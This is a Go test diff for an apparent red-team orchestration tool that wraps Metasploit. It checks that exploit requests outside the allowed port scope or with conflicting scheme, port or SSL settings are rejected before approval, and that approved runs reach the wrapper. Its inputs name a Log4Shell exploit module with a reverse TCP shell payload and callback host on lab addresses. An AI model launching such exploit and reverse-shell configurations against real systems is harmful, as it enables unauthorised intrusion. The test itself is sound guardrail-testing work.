@@ -194,3 +194,64 @@ func itoa(n int) string {
 	}
 	return string(b)
 }
+
+func TestMetasploitURLTargetScopePortsAndWrapperPayload(t *testing.T) {
+	f := newSvcFixture(t)
+	require.NoError(t, f.st.AddScopeRule(f.ctx, domain.ScopeRule{
+		ID: "scope-http80", EngagementID: "eng-lab", Type: domain.ScopeCIDR,
+		Value: "10.20.0.0/24", Ports: "80", CreatedAt: f.now,
+	}))
+	require.NoError(t, f.st.CreateSegment(f.ctx, domain.Segment{
+		ID: "seg-msf-url", EngagementID: "eng-lab", Name: "rt-lab-msf-url", Zone: domain.ZoneInternal,
+		CIDR: "10.20.0.0/24", Profile: domain.SegmentProfileL3, AttributesJSON: "{}", CreatedAt: f.now, UpdatedAt: f.now,
+	}))
+	sess := f.createWithApproval(t, CreateInput{EngagementID: "eng-lab", RunID: "run-msf-url", NodeID: "n-msf", Profile: "metasploit", SegmentID: "seg-msf-url"})
+	require.NoError(t, f.manager.Start(f.ctx, sess.ID))
+
+	// https URL defaults to 443 which is outside the port-80-only scope rule;
+	// it must fail before any approval request.
+	before, _ := f.st.ListApprovals(f.ctx, "", "eng-lab")
+	httpsInput := `{"module":"exploit/multi/http/log4shell_header_injection","target":"https://10.20.0.5/","payload":"linux/x64/shell/reverse_tcp"}`
+	err := f.manager.Action(f.ctx, ActionRequest{SessionID: sess.ID, ActionID: "act-https", Action: "exploit_run", InputJSON: httpsInput})
+	require.Error(t, err)
+	require.NotErrorIs(t, err, &StepUpRequiredError{})
+	after, _ := f.st.ListApprovals(f.ctx, "", "eng-lab")
+	require.Len(t, after, len(before), "out-of-scope URL port must fail before approval request")
+
+	// Scheme/port/RPORT/SSL conflicts fail closed before approval.
+	for _, input := range []string{
+		`{"module":"exploit/multi/http/log4shell_header_injection","target":"https://10.20.0.5/","options":{"RPORT":80},"payload":"linux/x64/shell/reverse_tcp"}`,
+		`{"module":"exploit/multi/http/log4shell_header_injection","target":"https://10.20.0.5/","options":{"SSL":false},"payload":"linux/x64/shell/reverse_tcp"}`,
+		`{"module":"exploit/multi/http/log4shell_header_injection","target":"http://10.20.0.5/","options":{"SSL":true},"payload":"linux/x64/shell/reverse_tcp"}`,
+		`{"module":"exploit/multi/http/log4shell_header_injection","target":"http://10.20.0.5:445/","payload":"linux/x64/shell/reverse_tcp"}`,
+	} {
+		err := f.manager.Action(f.ctx, ActionRequest{SessionID: sess.ID, ActionID: "act-conflict", Action: "exploit_run", InputJSON: input})
+		require.Error(t, err, input)
+		after2, _ := f.st.ListApprovals(f.ctx, "", "eng-lab")
+		require.Len(t, after2, len(before), input)
+	}
+
+	// Allowed http URL default port 80 proceeds to policy approval.
+	okInput := `{"module":"exploit/multi/http/log4shell_header_injection","target":"http://10.20.0.5/","payload":"linux/x64/shell/reverse_tcp"}`
+	var step *StepUpRequiredError
+	err = f.manager.Action(f.ctx, ActionRequest{SessionID: sess.ID, ActionID: "act-http-ok", Action: "exploit_run", InputJSON: okInput})
+	require.ErrorAs(t, err, &step)
+	require.Equal(t, "destructive", step.Class)
+
+	// Approved exploit run forwards payload and allowlisted options to wrapper.
+	exploitInput := `{"module":"exploit/multi/http/log4shell_header_injection","target":"http://10.20.0.5:80/","options":{"RPORT":80,"LHOST":"10.20.0.4","LPORT":4444},"payload":"linux/x64/shell/reverse_tcp"}`
+	err = f.manager.Action(f.ctx, ActionRequest{SessionID: sess.ID, ActionID: "act-wrap", Action: "exploit_run", InputJSON: exploitInput})
+	require.ErrorAs(t, err, &step)
+	_, err = f.approvals.Decide(f.ctx, step.ApprovalID, domain.ApprovalApproved, "ok")
+	require.NoError(t, err)
+	require.NoError(t, f.manager.Action(f.ctx, ActionRequest{SessionID: sess.ID, ActionID: "act-wrap", Action: "exploit_run", InputJSON: exploitInput, ApprovalID: step.ApprovalID, ApprovalHash: step.ApprovalHash}))
+	require.NotEmpty(t, f.rt.execs)
+	argv := strings.Join(f.rt.execs[len(f.rt.execs)-1], " ")
+	for _, want := range []string{
+		"/usr/local/bin/pwnix-msf", "--module-id exploit/multi/http/log4shell_header_injection",
+		"--target http://10.20.0.5:80/", "--payload linux/x64/shell/reverse_tcp",
+		"--option LHOST=10.20.0.4", "--option LPORT=4444", "--option RPORT=80",
+	} {
+		require.Contains(t, argv, want)
+	}
+}
